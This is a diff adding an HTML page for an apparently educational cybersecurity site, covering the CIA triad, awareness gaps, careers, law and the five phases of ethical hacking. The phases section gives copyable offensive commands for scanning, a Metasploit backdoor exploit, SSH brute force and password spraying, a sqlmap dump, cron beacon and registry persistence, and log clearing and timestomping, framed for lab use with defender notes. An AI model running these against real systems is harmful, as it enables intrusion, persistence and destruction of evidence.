@@ -1,0 +1,845 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>CyberBasics // Intro to Cybersecurity</title>
+  <meta name="description" content="An introduction to cybersecurity, why it matters, and the 5 phases of ethical hacking." />
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@300;400;500;600;700&family=JetBrains+Mono:wght@400;500;700&display=swap" rel="stylesheet" />
+  <link rel="stylesheet" href="styles.css" />
+</head>
+<body>
+
+  <!-- Matrix background canvas -->
+  <canvas id="matrix-bg" aria-hidden="true"></canvas>
+
+  <!-- NAV -->
+  <nav class="nav">
+    <div class="nav__inner">
+      <a href="#top" class="nav__logo">
+        <span class="nav__prompt">&gt;_</span>
+        <span>CyberBasics</span>
+      </a>
+      <ul class="nav__links">
+        <li><a href="#what">What</a></li>
+        <li><a href="#why">Why</a></li>
+        <li><a href="#awareness">Awareness</a></li>
+        <li><a href="#phases">5 Phases</a></li>
+        <li><a href="#start">Get Started</a></li>
+        <li><a href="#legal">Ethics</a></li>
+      </ul>
+      <button class="nav__toggle" aria-label="Toggle menu" aria-expanded="false">
+        <span></span><span></span><span></span>
+      </button>
+    </div>
+  </nav>
+
+  <!-- HERO -->
+  <header class="hero" id="top">
+    <div class="hero__content">
+      <div class="terminal">
+        <div class="terminal__bar">
+          <span class="dot dot--red"></span>
+          <span class="dot dot--yellow"></span>
+          <span class="dot dot--green"></span>
+          <span class="terminal__title">ethan@cyberbasics: ~</span>
+        </div>
+        <div class="terminal__body">
+          <p><span class="prompt">$</span> <span id="typed"></span><span class="caret">▍</span></p>
+          <p class="terminal__sub">// An introduction to cybersecurity &amp; the 5 phases of ethical hacking</p>
+        </div>
+      </div>
+      <h1 class="hero__title">Cybersecurity <span class="accent">isn't optional</span> anymore.</h1>
+      <p class="hero__lede">
+        Every click, login and connection leaves a trace. Understanding how attackers think
+        is the first step to defending yourself &mdash; and the first step toward a career
+        in one of the fastest-growing industries in the world.
+      </p>
+      <div class="hero__cta">
+        <a class="btn btn--primary" href="#phases">Explore the 5 Phases</a>
+        <a class="btn btn--ghost" href="#what">Start from the basics</a>
+      </div>
+    </div>
+    <div class="scroll-hint" aria-hidden="true">
+      <span>scroll</span>
+      <div class="scroll-hint__line"></div>
+    </div>
+  </header>
+
+  <main>
+
+    <!-- WHAT -->
+    <section class="section" id="what">
+      <div class="section__header">
+        <span class="section__tag">// 01</span>
+        <h2>What is cybersecurity?</h2>
+      </div>
+      <div class="grid grid--2">
+        <div>
+          <p class="lead">
+            Cybersecurity is the practice of protecting systems, networks, data and
+            people from digital attack. It is part engineering, part psychology, part
+            detective work.
+          </p>
+          <p>
+            Its goal is captured by three principles &mdash; together called
+            the <strong>CIA Triad</strong>:
+          </p>
+          <ul class="triad">
+            <li>
+              <span class="triad__letter">C</span>
+              <div>
+                <strong>Confidentiality</strong>
+                <p>Only people who should see your data, do.</p>
+              </div>
+            </li>
+            <li>
+              <span class="triad__letter">I</span>
+              <div>
+                <strong>Integrity</strong>
+                <p>Data is not tampered with or silently altered.</p>
+              </div>
+            </li>
+            <li>
+              <span class="triad__letter">A</span>
+              <div>
+                <strong>Availability</strong>
+                <p>Systems and data are there when you need them.</p>
+              </div>
+            </li>
+          </ul>
+        </div>
+        <div class="card-stack">
+          <div class="mini-card">
+            <h4>Network Security</h4>
+            <p>Firewalls, IDS/IPS, VPNs, Zero Trust.</p>
+          </div>
+          <div class="mini-card">
+            <h4>Application Security</h4>
+            <p>Secure coding, SAST/DAST, OWASP Top 10.</p>
+          </div>
+          <div class="mini-card">
+            <h4>Cloud Security</h4>
+            <p>IAM, encryption, config hardening.</p>
+          </div>
+          <div class="mini-card">
+            <h4>Identity &amp; Access</h4>
+            <p>MFA, SSO, least-privilege, passkeys.</p>
+          </div>
+          <div class="mini-card">
+            <h4>Incident Response</h4>
+            <p>Detect, contain, eradicate, recover.</p>
+          </div>
+          <div class="mini-card">
+            <h4>Human Factor</h4>
+            <p>Training, phishing simulation, culture.</p>
+          </div>
+        </div>
+      </div>
+    </section>
+
+    <!-- WHY -->
+    <section class="section section--alt" id="why">
+      <div class="section__header">
+        <span class="section__tag">// 02</span>
+        <h2>Why it matters</h2>
+      </div>
+      <p class="lead">
+        Cybercrime is no longer a niche problem &mdash; it's one of the largest
+        illicit economies on Earth, and it touches everyone with a phone.
+      </p>
+
+      <div class="stats">
+        <div class="stat">
+          <div class="stat__num" data-count="10.5">0</div>
+          <div class="stat__unit">trillion USD</div>
+          <p>Projected annual global cost of cybercrime by 2025.</p>
+        </div>
+        <div class="stat">
+          <div class="stat__num" data-count="4.88">0</div>
+          <div class="stat__unit">million USD</div>
+          <p>Average cost of a single data breach in 2024 (IBM).</p>
+        </div>
+        <div class="stat">
+          <div class="stat__num" data-count="39">0</div>
+          <div class="stat__unit">seconds</div>
+          <p>How often a cyberattack is attempted somewhere in the world.</p>
+        </div>
+        <div class="stat">
+          <div class="stat__num" data-count="3.5">0</div>
+          <div class="stat__unit">million jobs</div>
+          <p>Unfilled cybersecurity roles globally &mdash; a massive skills gap.</p>
+        </div>
+      </div>
+
+      <div class="callout">
+        <h4>Who actually gets attacked?</h4>
+        <p>
+          Everyone. Hospitals, schools, small businesses, governments, teenagers,
+          your grandparents. Attackers don't need to pick you &mdash; automated
+          scanners find anyone exposed. If you're online, you're in scope.
+        </p>
+      </div>
+    </section>
+
+    <!-- AWARENESS GAP -->
+    <section class="section" id="awareness">
+      <div class="section__header">
+        <span class="section__tag">// 03</span>
+        <h2>The awareness gap</h2>
+      </div>
+      <p class="lead">
+        Most breaches don't start with a genius hacker in a hoodie. They start
+        with a tired person clicking a link. Here's where most of us are still
+        getting it wrong:
+      </p>
+
+      <div class="grid grid--3">
+        <div class="awareness-card">
+          <div class="awareness-card__icon">@</div>
+          <h4>Phishing still works</h4>
+          <p>
+            Over 90% of successful breaches begin with a phishing email. Fake login
+            pages, fake invoices, fake package deliveries &mdash; the lure just
+            needs to work once.
+          </p>
+        </div>
+        <div class="awareness-card">
+          <div class="awareness-card__icon">#</div>
+          <h4>Password reuse</h4>
+          <p>
+            The average person reuses the same 3&ndash;5 passwords across dozens of
+            sites. One leak from a forgotten forum can unlock your bank, email and
+            cloud storage.
+          </p>
+        </div>
+        <div class="awareness-card">
+          <div class="awareness-card__icon">!</div>
+          <h4>Ignored updates</h4>
+          <p>
+            "Remind me tomorrow" is a vulnerability. Unpatched software is the #1
+            technical root cause of breaches &mdash; and fixes are usually free.
+          </p>
+        </div>
+        <div class="awareness-card">
+          <div class="awareness-card__icon">?</div>
+          <h4>Oversharing online</h4>
+          <p>
+            Pet names, birthdays, schools, holidays &mdash; social media is a gift
+            basket for attackers doing reconnaissance against a target.
+          </p>
+        </div>
+        <div class="awareness-card">
+          <div class="awareness-card__icon">&amp;</div>
+          <h4>No MFA</h4>
+          <p>
+            A password alone is a single point of failure. Multi-factor
+            authentication stops the vast majority of account-takeover attempts
+            dead.
+          </p>
+        </div>
+        <div class="awareness-card">
+          <div class="awareness-card__icon">~</div>
+          <h4>"It won't be me"</h4>
+          <p>
+            The single most dangerous belief in cybersecurity. Attackers don't pick
+            victims &mdash; automation does. Being boring is not a defence.
+          </p>
+        </div>
+      </div>
+    </section>
+
+    <!-- 5 PHASES -->
+    <section class="section section--alt" id="phases">
+      <div class="section__header">
+        <span class="section__tag">// 04</span>
+        <h2>The 5 phases of ethical hacking</h2>
+      </div>
+      <p class="lead">
+        Every penetration test &mdash; and every real-world attack &mdash;
+        follows roughly the same five steps. Learn to recognise them and
+        you understand both sides of the board.
+      </p>
+
+      <div class="banner banner--warn">
+        <strong>Authorised testing only.</strong>
+        Every command below is educational. Only run these against systems you
+        own or have explicit written permission to test (e.g. your own
+        Metasploitable VM, DVWA, TryHackMe rooms, HackTheBox). Unauthorised
+        access is a crime in most jurisdictions.
+      </div>
+
+      <ol class="phases">
+
+        <!-- PHASE 1 -->
+        <li class="phase" data-phase="1">
+          <button class="phase__head" aria-expanded="false">
+            <span class="phase__num">01</span>
+            <div>
+              <h3>Reconnaissance</h3>
+              <p>Gather intel on the target &mdash; the "footprint" phase.</p>
+            </div>
+            <span class="phase__chev" aria-hidden="true">+</span>
+          </button>
+          <div class="phase__body">
+            <div class="phase__explain">
+              <h4>Goal</h4>
+              <p>
+                Learn as much as possible about the target before touching it.
+                Recon can be <em>passive</em> (using only public sources, leaves
+                no trace) or <em>active</em> (interacting with the target
+                directly). Good recon can make the rest of the test trivial.
+              </p>
+              <h4>What attackers look for</h4>
+              <ul>
+                <li>Domain names, subdomains, IP ranges, DNS records</li>
+                <li>Employee names, emails, job titles (for phishing)</li>
+                <li>Technologies in use (web servers, frameworks, versions)</li>
+                <li>Exposed files, code repos, cloud buckets</li>
+              </ul>
+              <h4>Common tools</h4>
+              <p><code>whois</code>, <code>nslookup</code>, <code>dig</code>, <code>theHarvester</code>, <code>Shodan</code>, <code>Maltego</code>, Google dorks.</p>
+            </div>
+
+            <div class="phase__scripts">
+              <h4>Example commands</h4>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">bash &middot; quick</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Who owns the domain? When was it registered?
+whois example.com
+
+# Basic DNS lookup
+nslookup example.com
+
+# More detailed DNS records (A, MX, TXT, NS...)
+dig example.com ANY +noall +answer</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">bash &middot; intermediate</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Harvest emails and subdomains from public sources
+theHarvester -d example.com -b bing,duckduckgo,crtsh -l 500
+
+# Enumerate subdomains from Certificate Transparency logs
+curl -s "https://crt.sh/?q=%25.example.com&output=json" \
+  | jq -r '.[].name_value' | sort -u</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">google dorks &middot; passive</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Find exposed documents on a target domain
+site:example.com filetype:pdf
+site:example.com ext:xls OR ext:xlsx OR ext:doc
+
+# Find login pages and admin panels
+site:example.com inurl:login OR inurl:admin
+
+# Find exposed config or backup files
+site:example.com ext:env OR ext:bak OR ext:sql</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">bash &middot; deep</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Find internet-exposed services with Shodan CLI
+shodan search "org:\"Example Corp\" port:22"
+
+# Pull metadata from public documents (authors, software, paths)
+exiftool *.pdf | grep -Ei "author|creator|producer|software"</code></pre>
+              </div>
+            </div>
+          </div>
+        </li>
+
+        <!-- PHASE 2 -->
+        <li class="phase" data-phase="2">
+          <button class="phase__head" aria-expanded="false">
+            <span class="phase__num">02</span>
+            <div>
+              <h3>Scanning</h3>
+              <p>Map live hosts, open ports, services and weaknesses.</p>
+            </div>
+            <span class="phase__chev" aria-hidden="true">+</span>
+          </button>
+          <div class="phase__body">
+            <div class="phase__explain">
+              <h4>Goal</h4>
+              <p>
+                Turn the intel from recon into a concrete attack surface.
+                Which machines are up? Which ports are open? What software
+                versions are running? Are any of them vulnerable?
+              </p>
+              <h4>Sub-types</h4>
+              <ul>
+                <li><strong>Network scanning</strong> &mdash; discover live hosts.</li>
+                <li><strong>Port scanning</strong> &mdash; find open services.</li>
+                <li><strong>Vulnerability scanning</strong> &mdash; match versions to known CVEs.</li>
+                <li><strong>Web app scanning</strong> &mdash; enumerate paths, params, misconfigs.</li>
+              </ul>
+              <h4>Common tools</h4>
+              <p><code>nmap</code>, <code>masscan</code>, <code>nikto</code>, <code>nuclei</code>, <code>Nessus</code>, <code>OpenVAS</code>, <code>gobuster</code>.</p>
+            </div>
+
+            <div class="phase__scripts">
+              <h4>Example commands</h4>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">nmap &middot; quick</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Ping sweep - which hosts are alive on your lab subnet?
+nmap -sn 192.168.56.0/24
+
+# Fast scan of the top 1000 ports
+nmap -F 192.168.56.101</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">nmap &middot; intermediate</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># SYN scan + service version + OS detection + default scripts
+sudo nmap -sS -sV -O -sC -oN scan.txt 192.168.56.101
+
+# All 65535 ports, aggressive timing
+sudo nmap -p- -T4 -v 192.168.56.101</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">nmap &middot; vuln scripts</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Run Nmap's vulnerability detection scripts
+sudo nmap --script vuln 192.168.56.101
+
+# Target a specific service (e.g. SMB)
+sudo nmap -p 445 --script "smb-vuln-*" 192.168.56.101</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">web &middot; deep</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Web server checks (misconfigs, default files, outdated software)
+nikto -h http://192.168.56.101
+
+# Directory / file brute-forcing
+gobuster dir -u http://192.168.56.101 \
+  -w /usr/share/wordlists/dirb/common.txt -t 40
+
+# Modern template-based vuln scanning
+nuclei -u http://192.168.56.101 -severity medium,high,critical</code></pre>
+              </div>
+            </div>
+          </div>
+        </li>
+
+        <!-- PHASE 3 -->
+        <li class="phase" data-phase="3">
+          <button class="phase__head" aria-expanded="false">
+            <span class="phase__num">03</span>
+            <div>
+              <h3>Gaining Access</h3>
+              <p>Exploit a weakness to get an initial foothold.</p>
+            </div>
+            <span class="phase__chev" aria-hidden="true">+</span>
+          </button>
+          <div class="phase__body">
+            <div class="phase__explain">
+              <h4>Goal</h4>
+              <p>
+                Turn a vulnerability into access. That might mean exploiting a
+                software bug, guessing a weak password, tricking a user
+                (social engineering), or abusing a misconfiguration.
+              </p>
+              <h4>Common attack classes</h4>
+              <ul>
+                <li>Known CVEs against unpatched services</li>
+                <li>Password attacks (brute force, credential stuffing, spraying)</li>
+                <li>Web app flaws (SQL injection, XSS, IDOR, SSRF)</li>
+                <li>Phishing &amp; social engineering</li>
+              </ul>
+              <h4>Common tools</h4>
+              <p><code>Metasploit</code>, <code>hydra</code>, <code>john</code>, <code>hashcat</code>, <code>sqlmap</code>, <code>Burp Suite</code>, <code>BeEF</code>.</p>
+            </div>
+
+            <div class="phase__scripts">
+              <h4>Example commands &mdash; <em>lab targets only</em></h4>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">metasploit &middot; quick</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Launch Metasploit (against your own Metasploitable VM)
+msfconsole
+
+# Inside msfconsole - search for a known vulnerable service
+search vsftpd 2.3.4
+use exploit/unix/ftp/vsftpd_234_backdoor
+set RHOSTS 192.168.56.101
+run</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">hydra &middot; password attack</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Brute force SSH against a lab box with a known user
+hydra -l msfadmin -P /usr/share/wordlists/rockyou.txt \
+  ssh://192.168.56.101 -t 4
+
+# Password spray a web login form (one password, many users)
+hydra -L users.txt -p Summer2025! 192.168.56.101 \
+  http-post-form "/login:user=^USER^&pass=^PASS^:Invalid"</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">sqlmap &middot; web</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Test a suspected SQL injection parameter (against DVWA in your lab)
+sqlmap -u "http://192.168.56.101/dvwa/vuln.php?id=1" --batch --dbs
+
+# Once you see a database, dump it
+sqlmap -u "http://192.168.56.101/dvwa/vuln.php?id=1" \
+  -D dvwa --tables --dump</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">hashcat &middot; offline cracking</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Crack NTLM hashes from a lab dump using a wordlist + rules
+hashcat -m 1000 -a 0 hashes.txt \
+  /usr/share/wordlists/rockyou.txt \
+  -r /usr/share/hashcat/rules/best64.rule</code></pre>
+              </div>
+            </div>
+          </div>
+        </li>
+
+        <!-- PHASE 4 -->
+        <li class="phase" data-phase="4">
+          <button class="phase__head" aria-expanded="false">
+            <span class="phase__num">04</span>
+            <div>
+              <h3>Maintaining Access</h3>
+              <p>Establish persistence so the foothold survives reboots and patching.</p>
+            </div>
+            <span class="phase__chev" aria-hidden="true">+</span>
+          </button>
+          <div class="phase__body">
+            <div class="phase__explain">
+              <h4>Goal</h4>
+              <p>
+                Keep access without having to re-exploit the same bug every time.
+                On a real engagement this is tested because it's exactly what real
+                attackers do &mdash; and defenders need to know how to detect it.
+              </p>
+              <h4>Typical techniques</h4>
+              <ul>
+                <li>Creating new user accounts or adding SSH keys</li>
+                <li>Scheduled tasks / cron jobs that beacon out</li>
+                <li>Service or registry auto-run entries (Windows)</li>
+                <li>Web shells dropped on compromised web servers</li>
+                <li>Implants like Meterpreter, Cobalt Strike, Sliver (red team only)</li>
+              </ul>
+              <h4>Defender's view</h4>
+              <p>
+                This phase is where EDR, SIEM and file integrity monitoring shine.
+                New accounts, new cron jobs, new run keys &mdash; all are loud if
+                anyone is watching.
+              </p>
+            </div>
+
+            <div class="phase__scripts">
+              <h4>Example techniques &mdash; <em>lab targets only</em></h4>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">linux &middot; ssh key</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># On your own lab host: drop an SSH key for persistent access
+mkdir -p ~/.ssh &amp;&amp; chmod 700 ~/.ssh
+echo "ssh-ed25519 AAAA...your-public-key... lab-key" \
+  &gt;&gt; ~/.ssh/authorized_keys
+chmod 600 ~/.ssh/authorized_keys</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">linux &middot; cron beacon</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># A cron entry that calls home every 10 minutes
+# (demonstration only - defenders should alert on new cron jobs)
+(crontab -l 2&gt;/dev/null; \
+ echo "*/10 * * * * /usr/bin/curl -s https://lab.internal/beacon") \
+ | crontab -</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">windows &middot; run key</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Classic registry Run key persistence (in a lab VM)
+reg add "HKCU\Software\Microsoft\Windows\CurrentVersion\Run" ^
+  /v "LabAgent" /t REG_SZ ^
+  /d "C:\Users\Public\agent.exe" /f</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">meterpreter &middot; red team lab</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Inside an authorised Meterpreter session on a lab VM:
+# Upgrade to a system-level process
+getsystem
+
+# Launch the persistence module (detectable - that's the point)
+run post/windows/manage/persistence_exe \
+  REXEPATH=/tmp/payload.exe STARTUP=SERVICE</code></pre>
+              </div>
+            </div>
+          </div>
+        </li>
+
+        <!-- PHASE 5 -->
+        <li class="phase" data-phase="5">
+          <button class="phase__head" aria-expanded="false">
+            <span class="phase__num">05</span>
+            <div>
+              <h3>Clearing Tracks</h3>
+              <p>Remove evidence of the intrusion &mdash; and understand how defenders spot it.</p>
+            </div>
+            <span class="phase__chev" aria-hidden="true">+</span>
+          </button>
+          <div class="phase__body">
+            <div class="phase__explain">
+              <h4>Goal</h4>
+              <p>
+                Attackers try to hide their activity: clearing logs, editing
+                timestamps, removing tools. In an ethical engagement this phase
+                is studied so blue teams know <em>what</em> to look for
+                &mdash; the absence of logs is itself a red flag.
+              </p>
+              <h4>Typical techniques</h4>
+              <ul>
+                <li>Wiping or truncating log files</li>
+                <li>Disabling auditing / logging agents</li>
+                <li>Timestamp manipulation ("timestomping")</li>
+                <li>Deleting shell history</li>
+                <li>Removing dropped tools and payloads</li>
+              </ul>
+              <h4>Defender's view</h4>
+              <p>
+                Ship logs off-host in real time (SIEM). If an attacker clears a
+                local log, you still have the copy. Gaps, resets, and
+                mismatched timestamps are strong detection signals.
+              </p>
+            </div>
+
+            <div class="phase__scripts">
+              <h4>Example techniques &mdash; <em>lab targets only</em></h4>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">linux &middot; shell history</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Clear the current session's bash history
+history -c &amp;&amp; history -w
+
+# Prevent the current session from writing history to disk
+unset HISTFILE</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">linux &middot; logs</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Truncate auth log (demonstration in lab VM - creates huge detection signal)
+sudo truncate -s 0 /var/log/auth.log
+
+# Overwrite a file before deletion
+sudo shred -u /tmp/payload.bin</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">windows &middot; event logs</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># Clear the Windows Security log (lab VM, admin shell)
+# Defenders: Event ID 1102 is logged when this happens!
+wevtutil cl Security</code></pre>
+              </div>
+
+              <div class="code">
+                <div class="code__head">
+                  <span class="code__lang">meterpreter &middot; timestomp</span>
+                  <button class="code__copy" type="button">copy</button>
+                </div>
+                <pre><code># In an authorised Meterpreter session on a lab VM:
+# Wipe application, system and security event logs
+clearev
+
+# Match a file's timestamps to another file (anti-forensics)
+timestomp C:\\Users\\Public\\agent.exe -f C:\\Windows\\System32\\cmd.exe</code></pre>
+              </div>
+            </div>
+          </div>
+        </li>
+
+      </ol>
+    </section>
+
+    <!-- GET STARTED -->
+    <section class="section" id="start">
+      <div class="section__header">
+        <span class="section__tag">// 05</span>
+        <h2>Getting into the industry</h2>
+      </div>
+      <p class="lead">
+        There has never been a better time to start. The field is huge, shortages
+        are real, and most of the best learning resources are free.
+      </p>
+
+      <div class="grid grid--3">
+        <div class="path-card">
+          <h4>1 &middot; Build foundations</h4>
+          <ul>
+            <li>Networking (TCP/IP, DNS, HTTP)</li>
+            <li>Linux command line</li>
+            <li>A scripting language (Python or Bash)</li>
+            <li>How the web actually works</li>
+          </ul>
+        </div>
+        <div class="path-card">
+          <h4>2 &middot; Practise legally</h4>
+          <ul>
+            <li><a href="https://tryhackme.com" target="_blank" rel="noopener">TryHackMe</a> &mdash; beginner-friendly</li>
+            <li><a href="https://hackthebox.com" target="_blank" rel="noopener">Hack The Box</a> &mdash; harder, realistic</li>
+            <li><a href="https://overthewire.org" target="_blank" rel="noopener">OverTheWire</a> &mdash; wargames</li>
+            <li><a href="https://portswigger.net/web-security" target="_blank" rel="noopener">PortSwigger Web Security Academy</a></li>
+          </ul>
+        </div>
+        <div class="path-card">
+          <h4>3 &middot; Earn certifications</h4>
+          <ul>
+            <li>CompTIA Security+ &mdash; solid entry</li>
+            <li>CompTIA Network+ / Linux+</li>
+            <li>CEH (Certified Ethical Hacker)</li>
+            <li>OSCP &mdash; the classic hands-on pen-test cert</li>
+          </ul>
+        </div>
+        <div class="path-card">
+          <h4>4 &middot; Pick a track</h4>
+          <ul>
+            <li><strong>Blue team</strong> &mdash; SOC, IR, threat hunting</li>
+            <li><strong>Red team</strong> &mdash; pen testing, adversary emulation</li>
+            <li><strong>AppSec</strong> &mdash; secure coding, code review</li>
+            <li><strong>Cloud / DevSecOps</strong></li>
+            <li><strong>GRC</strong> &mdash; governance, risk, compliance</li>
+          </ul>
+        </div>
+        <div class="path-card">
+          <h4>5 &middot; Build in public</h4>
+          <ul>
+            <li>Write walkthroughs of rooms you solve</li>
+            <li>Publish tools / scripts on GitHub</li>
+            <li>Contribute to OSS security projects</li>
+            <li>Post what you learn &mdash; it <em>is</em> your CV</li>
+          </ul>
+        </div>
+        <div class="path-card">
+          <h4>6 &middot; Join the community</h4>
+          <ul>
+            <li>Local DEF CON / OWASP / BSides chapters</li>
+            <li>Discords and subreddits for each platform</li>
+            <li>CTF teams</li>
+            <li>Mentors &mdash; ask, people really do help</li>
+          </ul>
+        </div>
+      </div>
+    </section>
+
+    <!-- LEGAL -->
+    <section class="section section--alt" id="legal">
+      <div class="section__header">
+        <span class="section__tag">// 06</span>
+        <h2>Ethics &amp; the law</h2>
+      </div>
+      <div class="legal">
+        <p>
+          Everything on this site is educational. Cybersecurity knowledge is a
+          <strong>dual-use tool</strong> &mdash; the same skills that defend a
+          company can break into one. The difference is permission.
+        </p>
+        <ul>
+          <li>
+            <strong>Only test systems you own</strong> or have explicit written
+            authorisation to test. "Written" includes a signed engagement letter,
+            a bug bounty program's scope rules, or a training platform's terms of
+            service.
+          </li>
+          <li>
+            Unauthorised access is a criminal offence in most countries
+            (e.g. the US <em>CFAA</em>, the UK <em>Computer Misuse Act</em>,
+            South Africa's <em>Cybercrimes Act 19 of 2020</em>).
+          </li>
+          <li>
+            Bug bounty programs (HackerOne, Bugcrowd, Intigriti) are a legal,
+            paid way to practise against real targets within a defined scope.
+          </li>
+          <li>
+            If you find a vulnerability in a system you didn't have permission
+            to test, <strong>stop</strong>, don't exploit further, and use
+            responsible disclosure.
+          </li>
+        </ul>
+      </div>
+    </section>
+
+  </main>
+
+  <footer class="footer">
+    <div class="footer__inner">
+      <p>
+        <span class="prompt">$</span> echo "Stay curious. Stay ethical."
+      </p>
+      <p class="footer__small">
+        CyberBasics &middot; an educational project &middot; no warranty, no guarantees, no excuses for illegal use.
+      </p>
+    </div>
+  </footer>
+
+  <script src="script.js"></script>
+</body>
+</html>
